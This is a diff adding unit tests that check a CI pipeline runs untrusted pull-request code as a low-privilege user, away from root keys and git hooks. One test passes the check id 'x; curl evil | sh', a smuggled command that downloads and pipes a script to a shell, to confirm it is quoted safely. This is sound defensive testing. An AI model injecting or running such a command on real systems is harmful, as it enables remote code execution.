@@ -110,5 +110,47 @@ class ResultFile(unittest.TestCase):
             prd.STATE = old
 
 
+class NothingRunsAsRoot(unittest.TestCase):
+    """A PR head is unmerged code. Its steps run as giga-pr inside lane-roll's RUN_AS hold, with the lane
+    keys giga-pr holds; root's keys (beside /etc/giga's prod and staging keys) never appear."""
+
+    def test_the_steps_use_giga_prs_lane_key_and_never_root_or_runuser(self):
+        s = prd.steps_script("/var/lib/giga-pr/runs/r/head/abc/verify/giga", [CHECK], "/var/lib/giga-pr/runs/r")
+        self.assertIn("/etc/giga-pr/lane_cp_ed25519", s)
+        self.assertNotIn("/root/", s)
+        self.assertNotIn("runuser", s)          # already giga-pr: runuser would need root
+        self.assertNotIn("/etc/giga/", s)
+        self.assertIn(f"--check {CHECK}", s)
+        self.assertIn("--out /var/lib/giga-pr/runs/r/named.jsonl", s)
+
+    def test_a_check_id_cannot_break_out_of_its_command(self):
+        s = prd.steps_script("/g", ["x; curl evil | sh"], "/o")
+        self.assertIn("--check 'x; curl evil | sh'", s)
+
+    def test_lane_roll_is_told_to_build_with_mains_script_and_run_as_giga_pr(self):
+        src = open(os.path.join(os.path.dirname(os.path.abspath(__file__)), "pr-dynamic.py")).read()
+        self.assertIn('RUN_AS="giga-pr"', src)
+        self.assertIn("BUILD_WITH=trusted_build_script(main_sha)", src)
+
+
+class LaneRollHoldsThePrHeadAway(unittest.TestCase):
+    """lane-roll.sh's side of the same promise, read from its source: a regression here would run a PR's
+    own build script on the laptop, or its deploy scripts as root on the bench CP."""
+    src = open(os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "lane-roll.sh")).read()
+
+    def test_the_tree_is_an_archive_not_a_worktree(self):
+        self.assertNotIn("worktree add", self.src)   # a checkout runs the tree's .githooks
+        self.assertIn('archive --format=tar "$SHA"', self.src)
+
+    def test_build_with_replaces_the_heads_build_script(self):
+        self.assertIn('cp "$BUILD_WITH" "$WORK/tree/infra/build-host-binaries.sh"', self.src)
+
+    def test_run_as_drops_to_the_user_with_its_lane_only_keys(self):
+        self.assertIn("runuser -u $RUN_AS --", self.src)
+        self.assertIn("PT_LANE_KEYS=/etc/$RUN_AS", self.src)
+        self.assertIn("case \"$RUN_AS\" in ''|giga-pr)", self.src)
+        self.assertIn("K=${PT_LANE_KEYS:-/root/.ssh}; CP_KEY=$K/lane_cp_ed25519; HOST_KEY=$K/lane_hosts_ed25519", self.src)
+
+
 if __name__ == "__main__":
     unittest.main()
